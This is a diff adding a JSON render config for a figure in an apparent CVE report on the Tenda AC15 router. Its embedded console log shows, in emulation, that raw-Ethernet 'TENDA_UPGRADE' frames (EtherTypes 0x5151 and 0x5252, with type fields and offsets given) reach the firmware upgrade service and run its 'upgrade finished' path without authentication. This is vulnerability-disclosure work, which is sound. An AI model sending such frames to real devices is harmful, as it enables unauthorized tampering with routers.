@@ -1,0 +1,15 @@
+{
+ "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Tenda/AC15__B13-30/image/5_emulation.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  13,
+  14,
+  15,
+  19,
+  20,
+  22
+ ],
+ "title": "Emulation: raw-Ethernet 'TENDA_UPGRADE' discovery frame gets a reply from the device; a type-4 frame makes it run the 'upgrade finished' path without authentication",
+ "code": "# same guest + a 2nd NIC wired to a host TCP socket (-netdev socket): the attacker-side LAN link;\n# the harness renames the first enumerated NIC to br0, so br0 is that NIC (52:54:00:12:34:57)\n\n# guest console: /bin/tendaupload &      (etc_ro/init.d/rcS:58 does this at every boot)\n######## STARTING PROGRAM #########\n######## RECEIVING DATA #########\n  242 0          0:00 /bin/tendaupload\nsk       RefCnt Type Proto  Iface R Rmem   User   Inode\n31c13ea4 3      10   5151   2     1 0      0      10142\n330f52cd 3      10   5252   2     1 0      0      10143\n\n$ host: send 1116-byte broadcast frame   EtherType 0x5151   \"TENDA_UPGRADE\"   type = 1\n$ host: received frame, len = 1116\n  dst 021122334455   src 525400123457   ethertype 5151\n  offset 14: 'TENDA_UPGRADE'   offset 48 (type): 0x0003\n\n$ host: send 1116-byte broadcast frame   EtherType 0x5252   \"TENDA_UPGRADE\"   type = 4\n# guest console:\n# Set All Led Blink !!!\n######## CONGRATULATIONS, UPDATED  #########\n  242 0          0:02 /bin/tendaupload\nls: /var/image: No such file or directory"
+}
